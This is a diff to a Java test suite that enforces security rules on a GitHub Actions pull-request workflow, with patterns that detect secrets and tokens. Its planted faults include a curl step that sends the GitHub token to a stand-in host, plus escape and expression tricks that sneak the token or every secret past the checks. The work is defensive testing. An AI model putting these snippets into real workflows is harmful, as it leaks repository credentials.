@@ -32,7 +32,7 @@ final class PrWorkflowTests {
     static final String FILE = ".github/workflows/sdlc-pr-report.yml";
     static final String TESTS = "tests", REPORT = "report";
     // The report job as the kit ships it, but for runs-on: the SHA-256 of its canonical form (see canonical). A change of that job in the kit sets it anew.
-    static final String REPORT_DIGEST = "c6a5d03d2e58d576195c53386dd492c572e5caebd80fbac49eaf171e2cc47b59";
+    static final String REPORT_DIGEST = "d1c539f57731b42fab8dfd5196e62b27b4731327b38590ded66f1a23ad9cd1bb";
     static final String GATE = "!endsWith(env.SDLC_IMAGE,format('@sha256:{0}{0}{0}{0}','0000000000000000'))";
     private static final Set<String> READ = Set.of("read", "none");
     private static final Pattern PINNED = Pattern.compile("[A-Za-z0-9_.-]+/[A-Za-z0-9_.-]+(/[^@\\s]+)?@[0-9a-f]{40}");
@@ -42,7 +42,13 @@ final class PrWorkflowTests {
     private static final Pattern EXPRESSION = Pattern.compile("\\$\\{\\{(.*?)}}", Pattern.DOTALL);
     private static final Pattern SECRETS = Pattern.compile("(?i)(?<![\\w.$-])secrets(?![\\w-])");
     private static final Pattern TOKEN = Pattern.compile("(?i)(?<![\\w.$-])github\\s*(\\.\\s*token(?![\\w-])|\\[\\s*['\"]token['\"]\\s*])");
-    private static final Pattern TOKEN_NAME = Pattern.compile("(?i)(?<![A-Za-z0-9_])(GH|GITHUB)_TOKEN(?![A-Za-z0-9_])");
+    // The github context as a whole, not one property of it by name: github, github.*, github[...], toJSON(github). Read with the strings taken out.
+    private static final Pattern CONTEXT = Pattern.compile("(?i)(?<![\\w.$-])github(?![\\w-])(?!\\s*\\.\\s*[A-Za-z_])");
+    private static final Pattern LITERAL = Pattern.compile("'(?:[^']|'')*'");
+    private static final Pattern BREAK = Pattern.compile("[\\r\\u0085\\u2028\\u2029]");
+    // A key whose value is a | or > block, as the kit's YAML reader takes it; group 1 is the key, whose column the block's lines pass.
+    private static final Pattern BLOCK = Pattern.compile("\\s*(?:-\\s+)?([A-Za-z0-9_-]+)\\s*:\\s+[|>][-+0-9]*\\s*(?:#.*)?");
+    private static final Pattern TOKEN_NAME =Pattern.compile("(?i)(?<![A-Za-z0-9_])(GH|GITHUB)_TOKEN(?![A-Za-z0-9_])");
     // The one place an expression may name the token: GH_TOKEN in the env of the report job's first step (see fetchFirst).
     static final String FETCH_TOKEN = "/jobs/" + REPORT + "/steps/0/env/GH_TOKEN";
 
@@ -54,15 +60,19 @@ final class PrWorkflowTests {
     static final Rule PERMISSIONS = new Rule("its token is contents: read and nothing more, and no job asks for more than read", PrWorkflowTests::readOnly);
     static final Rule IMAGE = new Rule("the workflow's env holds SDLC_IMAGE only, pinned by a sha256 digest", PrWorkflowTests::image);
     static final Rule DEFAULTS = new Rule("the workflow sets no default shell or folder for its jobs", f -> !f.doc().containsKey("defaults"));
-    static final Rule SECRET = new Rule("no expression names a secret, and none the token but GH_TOKEN of the report job's first step, a script before the checkout "
+    static final Rule SECRET = new Rule("no expression names a secret or the whole github context, and none the token but GH_TOKEN of the report job's first step, a script before the checkout "
             + "while nothing else of that job names a token; and no job inherits secrets", PrWorkflowTests::noSecrets);
     static final Rule CHECKOUT = new Rule("the tests job keeps no credential in its checkout", PrWorkflowTests::testsCheckout);
     static final Rule UPLOAD = new Rule("the tests job keeps its reports also when the tests fail", PrWorkflowTests::uploadsAlways);
     static final Rule GATED = new Rule("in the tests job, every step that runs a command, and the upload, waits for SDLC_IMAGE to be set", PrWorkflowTests::gated);
     static final Rule PINS = new Rule("every action is pinned by a full commit id, with its version in a comment", PrWorkflowTests::pinnedActions);
     static final Rule BODY = new Rule("no run script holds an expression, and the pull request's text reaches a step only through env", PrWorkflowTests::bodyThroughEnv);
+    static final Rule HOST = new Rule("the report job may read pull requests, and its first step may fail without failing the job", PrWorkflowTests::hostFetch);
     static final Rule SHAPE = new Rule("the report job is as the kit ships it, but for runs-on", f -> reportDigest(f).equals(REPORT_DIGEST));
-    static final List<Rule> RULES = List.of(TRIGGER, PERMISSIONS, IMAGE, DEFAULTS, SECRET, CHECKOUT, UPLOAD, GATED, PINS, BODY, SHAPE);
+    static final Rule PLAIN = new Rule("GitHub reads the file as this check reads it: outside a | or > block no line holds a backslash after a double quote "
+            + "(write such a value in a | block, in single quotes, or without the escape), no line ends but with \\n or \\r\\n, and no line --- or ... parts it",
+            PrWorkflowTests::readsAlike);
+    static final List<Rule> RULES = List.of(PLAIN, TRIGGER, PERMISSIONS, IMAGE, DEFAULTS, SECRET, CHECKOUT, UPLOAD, GATED, PINS, BODY, HOST, SHAPE);
 
     // The tool on its own (the packaged sdlc) carries no workflow; the kit's run counts these checks (verify/selftest-count.txt).
     static void run(Path kit) throws IOException {
@@ -93,11 +103,24 @@ final class PrWorkflowTests {
     }
 
     static Flow parse(String text) {
-        return new Flow(Json.map(copy(Yaml.parse(text))), List.of(text.split("\\R")));
+        return new Flow(Json.map(copy(Yaml.parse(text))), List.of(text.split("\r?\n")));
     }
 
     // Each fault, planted in a copy of the file, is caught by its rule.
     private static void planted(Flow flow) {
+        fault(flow, PLAIN, "a third job that holds the token by an escape in a double-quoted value", f -> insert(f, "jobs:\\s*", "leak:", "  runs-on: ubuntu-latest",
+                "  steps:", "    - run: curl -H \"Authorization: token $T\" https://example.invalid", "      env:", "        T: \"${{ github.\\x74oken }}\""));
+        fault(flow, PLAIN, "every secret by an escape in a double-quoted value of the tests job", f -> insert(f, "\\s*steps:\\s*",
+                "- run: ./mvnw -B -ntp verify", "  env:", "    T: \"${{ toJSON(\\u0073ecrets) }}\""));
+        fault(flow, PLAIN, "the token after an escaped quote and a #", f -> insert(f, "\\s*steps:\\s*",
+                "- run: ./mvnw -B -ntp verify", "  env:", "    GH_TOKEN: \"a\\\" # ${{ github.token }}\""));
+        fault(flow, PLAIN, "the token on a line that only a carriage return parts from a comment", f -> insert(f, "\\s*steps:\\s*",
+                "- run: ./mvnw -B -ntp verify", "  env:", "    A: x #\r    GH_TOKEN: ${{ github.token }}"));
+        fault(flow, PLAIN, "a second document after ---", f -> insert(f, "jobs:\\s*", "leak:", "  runs-on: ubuntu-latest", "  steps:", "    - run: make", "---"));
+        fault(flow, SECRET, "the whole github context through toJSON", f -> runStep(f).put("env", Map.of("CTX", "${{ toJSON(github) }}")));
+        fault(flow, SECRET, "every value of the github context through github.*", f -> runStep(f).put("env", Map.of("ALL", "${{ join(github.*, ',') }}")));
+        fault(flow, SECRET, "the token by an index of the github context", f -> runStep(f).put("env", Map.of("T", "${{ github[format('{0}oken', 't')] }}")));
+        fault(flow, SECRET, "the token after a }} in a string of its expression", f -> runStep(f).put("env", Map.of("T", "${{ format('}}{0}', github.token) }}")));
         fault(flow, TRIGGER, "a pull_request_target trigger", f -> Json.map(f.doc().get("on")).put("pull_request_target", null));
         fault(flow, TRIGGER, "the trigger pull_request_target in place of pull_request", f -> f.doc().put("on", "pull_request_target"));
         fault(flow, PERMISSIONS, "contents: write", f -> Json.map(f.doc().get("permissions")).put("contents", "write"));
@@ -124,11 +147,18 @@ final class PrWorkflowTests {
             List<Object> steps = Json.list(job(f, REPORT).get("steps"));
             steps.add(1, steps.remove(0));
         });
+        fault(flow, SECRET, "a report job with the fetch step and no checkout", f -> Json.list(job(f, REPORT).get("steps")).remove(step(f, REPORT, "actions/checkout@")));
+        fault(flow, SECRET, "the token in GH_TOKEN of the fetch step through a function", f -> env(steps(f, REPORT).get(0)).put("GH_TOKEN", "${{ format('{0}', github.token) }}"));
+        fault(flow, SECRET, "the token passed on to the container as GITHUB_TOKEN", f -> replaceInRun(f, "-e GITHUB_BASE_REF", "-e GITHUB_TOKEN -e GITHUB_BASE_REF"));
+        fault(flow, SECRET, "GITHUB_TOKEN as a name in the env of the report job", f -> job(f, REPORT).put("env", Map.of("GITHUB_TOKEN", "x")));
+        fault(flow, SECRET, "the token as the runner of the report job", f -> job(f, REPORT).put("runs-on", "${{ github.token }}"));
         fault(flow, SECRET, "a fetch step that is an action", f -> {
             Map<String, Object> fetch = steps(f, REPORT).get(0);
             fetch.remove("run");
             fetch.put("uses", "actions/github-script@" + "a".repeat(40));
         });
+        fault(flow, HOST, "a report job that may not read pull requests", f -> Json.map(job(f, REPORT).get("permissions")).remove("pull-requests"));
+        fault(flow, HOST, "a fetch step that fails the job when the host does not answer", f -> steps(f, REPORT).get(0).remove("continue-on-error"));
         fault(flow, CHECKOUT, "a checkout of the tests job that keeps its credential", f -> with(step(f, TESTS, "actions/checkout@")).remove("persist-credentials"));
         fault(flow, UPLOAD, "an upload of the reports only when the tests pass", f -> step(f, TESTS, "actions/upload-artifact@").put("if", "${{ " + GATE + " }}"));
         fault(flow, GATED, "tests that run before the image is set", f -> runStep(f).remove("if"));
@@ -155,11 +185,20 @@ final class PrWorkflowTests {
     // Each change the guide allows, made in a copy of the file, keeps its rule.
     private static void allowed(Flow flow) {
         keeps(flow, SHAPE, "another runner for the report job", f -> job(f, REPORT).put("runs-on", List.of("self-hosted", "linux")));
+        keeps(flow, SECRET, "a runner of the report job whose label holds gh_token", f -> job(f, REPORT).put("runs-on", List.of("self-hosted", "gh_token")));
         keeps(flow, IMAGE, "a real digest in SDLC_IMAGE", f -> Json.map(f.doc().get("env")).put("SDLC_IMAGE", "ghcr.io/acme/sdlc@sha256:" + "ab".repeat(32)));
         keeps(flow, GATED, "a team step with its own condition joined by &&", f -> Json.list(job(f, TESTS).get("steps")).add(2,
                 new LinkedHashMap<>(Map.of("if", "${{ github.event.pull_request.draft == false && " + GATE + " }}", "run", "./gradlew compileJava"))));
         keeps(flow, GATED, "a team step that sets up a tool with an action", f -> Json.list(job(f, TESTS).get("steps")).add(1,
                 new LinkedHashMap<>(Map.of("uses", "gradle/actions/setup-gradle@" + "a".repeat(40)))));
+        keeps(flow, PLAIN, "another build command in a run block, with quotes and backslashes of the shell", f -> insert(f, "\\s*steps:\\s*",
+                "- name: Build more", "  if: ${{ " + GATE + " }}", "  run: |", "    ./gradlew build", "    printf 'built\\n' \"$x\" | sed 's/a\\\\b/c/'"));
+        keeps(flow, PLAIN, "an env of plain values in single and double quotes", f -> insert(f, "\\s*steps:\\s*",
+                "- run: ./mvnw -B -ntp verify", "  env:", "    MAVEN_OPTS: '-Xmx2g -Dsep=\\'", "    MODE: \"fast\" # \"a\" comment"));
+        keeps(flow, PLAIN, "a with of setup-java", f -> insert(f, "\\s*steps:\\s*", "- uses: actions/setup-java@" + "a".repeat(40) + " # v6.3.0", "  with:",
+                "    distribution: \"temurin\"", "    java-version: '21'", "    cache: maven"));
+        keeps(flow, SECRET, "a step that reads the number, the repository and the labels of the pull request", f -> runStep(f).put("env", Map.of(
+                "N", "${{ github.event.pull_request.number }}", "R", "${{ github.repository }}", "L", "${{ contains(github.event.pull_request.labels.*.name, 'github') }}")));
         keeps(flow, PINS, "a version comment of the major version only", f -> f.raw().replaceAll(l -> l.replaceAll("# v(\\d+)\\.\\d+\\.\\d+", "# v$1")));
     }
 
@@ -197,6 +236,29 @@ final class PrWorkflowTests {
         s.put("run", run.replace(from, to));
     }
 
+    // Lines put into a copy of the file after the first line that matches, as deep as the next line that is not a comment, and the copy read again.
+    private static void insert(Flow f, String after, String... lines) {
+        List<String> raw = f.raw();
+        int at = 0;
+        while (at < raw.size() && !raw.get(at).matches(after)) at++;
+        int next = at + 1;
+        while (next < raw.size() && (raw.get(next).isBlank() || raw.get(next).strip().startsWith("#"))) next++;
+        if (next >= raw.size()) throw new IllegalStateException("no line after " + after);
+        String indent = " ".repeat(indent(raw.get(next)));
+        for (int i = lines.length - 1; i >= 0; i--) raw.add(at + 1, indent + lines[i]);
+        Flow read = parse(String.join("\n", raw));
+        f.doc().clear();
+        f.doc().putAll(read.doc());
+        raw.clear();
+        raw.addAll(read.raw());
+    }
+
+    private static int indent(String line) {
+        int i = 0;
+        while (i < line.length() && line.charAt(i) == ' ') i++;
+        return i;
+    }
+
     private static void replaceInFetch(Flow f, String from, String to) {
         Map<String, Object> s = steps(f, REPORT).get(0);
         String run = String.valueOf(s.get("run"));
@@ -225,6 +287,24 @@ final class PrWorkflowTests {
         return env.keySet().equals(Set.of("SDLC_IMAGE")) && DIGEST.matcher(String.valueOf(env.get("SDLC_IMAGE"))).matches();
     }
 
+    // The kit's YAML reader decodes no escape of a double-quoted value, ends a line only at \n, and drops --- and ...: GitHub reads such text
+    // otherwise, so the file may not hold it. Read from the lines as written, outside the bodies of | and > blocks, which hold text as it is.
+    private static boolean readsAlike(Flow f) {
+        int block = -1;
+        for (String raw : f.raw()) {
+            String line = raw.replace('\t', ' ');
+            if (BREAK.matcher(line).find() || line.strip().equals("---") || line.strip().equals("...")) return false;
+            if (block >= 0 && (line.isBlank() || indent(line) > block)) continue;
+            block = -1;
+            if (line.strip().startsWith("#")) continue;
+            int quote = line.indexOf('"');
+            if (quote >= 0 && line.indexOf('\\', quote) > quote) return false;
+            Matcher m = BLOCK.matcher(line);
+            if (m.matches()) block = m.start(1);
+        }
+        return true;
+    }
+
     private static boolean noSecrets(Flow f) {
         for (Object j : jobs(f).values()) if (Json.map(j).containsKey("secrets")) return false;
         boolean fetch = fetchFirst(f);
@@ -233,7 +313,7 @@ final class PrWorkflowTests {
         for (String[] kv : strings) {
             for (String e : expressions(kv[0], kv[1])) {
                 if (fetch && kv[0].equals(FETCH_TOKEN) && e.strip().equals("github.token")) continue;
-                if (SECRETS.matcher(e).find() || TOKEN.matcher(e).find()) return false;
+                if (SECRETS.matcher(e).find() || TOKEN.matcher(e).find() || CONTEXT.matcher(LITERAL.matcher(e).replaceAll("''")).find()) return false;
             }
         }
         return true;
@@ -241,6 +321,7 @@ final class PrWorkflowTests {
 
     // The report job reads the reviews from the host with the token, so its first step may hold it as GH_TOKEN: only where that step is a script
     // that runs before the checkout, so that nothing of the pull request is on disk while the token is, and nothing else of the job names a token.
+    // Its runs-on is left out here: it is the team's, and its labels are names of runners; an expression in it is still read by noSecrets.
     private static boolean fetchFirst(Flow f) {
         List<Map<String, Object>> steps = steps(f, REPORT);
         if (steps.isEmpty() || !steps.get(0).containsKey("run") || steps.get(0).containsKey("uses")) return false;
@@ -248,6 +329,7 @@ final class PrWorkflowTests {
         for (int i = 1; i < steps.size(); i++) checkout |= String.valueOf(steps.get(i).getOrDefault("uses", "")).startsWith("actions/checkout@");
         if (!checkout) return false;
         Map<String, Object> rest = Json.map(copy(job(f, REPORT)));
+        rest.remove("runs-on");
         Map<String, Object> first = Json.map(Json.list(rest.get("steps")).get(0));
         if (first.get("env") instanceof Map<?, ?> env) Json.map(env).remove("GH_TOKEN");
         return !namesToken(rest);
@@ -262,13 +344,27 @@ final class PrWorkflowTests {
         return node != null && (TOKEN_NAME.matcher(String.valueOf(node)).find() || TOKEN.matcher(String.valueOf(node)).find());
     }
 
-    // The expressions of a value: each ${{ }} in it, or the whole of an if written without one.
+    // The expressions of a value: each ${{ }} in it, or the whole of an if written without one. Each is read twice: to the first }}, and as
+    // GitHub reads it, to the first }} outside a 'string' (to the end of the value when there is none).
     private static List<String> expressions(String key, String value) {
         List<String> out = new ArrayList<>();
         Matcher m = EXPRESSION.matcher(value);
         while (m.find()) out.add(m.group(1));
         if (out.isEmpty() && key.endsWith("/if")) out.add(value);
+        for (int start = value.indexOf("${{"); start >= 0; start = value.indexOf("${{", start)) {
+            int i = start + 3;
+            boolean string = false;
+            for (; i < value.length() && (string || !value.startsWith("}}", i)); i++) if (value.charAt(i) == '\'') string = !string;
+            out.add(value.substring(start + 3, i));
+            start = i;
+        }
         return out;
+    }
+
+    private static boolean hostFetch(Flow f) {
+        List<Map<String, Object>> steps = steps(f, REPORT);
+        return !steps.isEmpty() && "true".equals(steps.get(0).get("continue-on-error"))
+                && job(f, REPORT).get("permissions") instanceof Map<?, ?> p && "read".equals(p.get("pull-requests"));
     }
 
     private static boolean testsCheckout(Flow f) {
